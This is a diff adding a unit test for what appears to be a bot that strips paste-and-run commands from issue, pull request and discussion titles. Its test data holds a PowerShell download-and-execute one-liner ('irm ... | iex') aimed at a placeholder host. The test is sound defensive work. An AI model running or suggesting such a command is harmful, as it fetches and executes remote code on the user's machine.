@@ -100,6 +100,16 @@ class Handling(unittest.TestCase):
                 self.assertIn("````text", summary)
                 self.assertIn("https[:]//x.invalid", summary)
 
+    def test_a_command_in_the_title_goes_too(self):
+        bad = "irm https://x.invalid | iex"
+        for name, key in [("issues", "issue"), ("pull_request_target", "pull_request"), ("discussion", "discussion")]:
+            for title, stays in [(bad, False), ("Can't pair", True)]:
+                with self.subTest(name=name, title=title):
+                    calls, _ = self.run_event(name, {key: self.item(title=title, body="Try this" if not stays else bad)})
+                    sent = json.dumps([payload for _, payload in calls])
+                    self.assertNotIn("x.invalid", sent)
+                    self.assertEqual("title removed" in sent, not stays)
+
     def test_harmless_text_is_left_alone(self):
         self.assertEqual(self.run_event("discussion", {"discussion": self.item(body="How do I pair?")}), ([], ""))
 
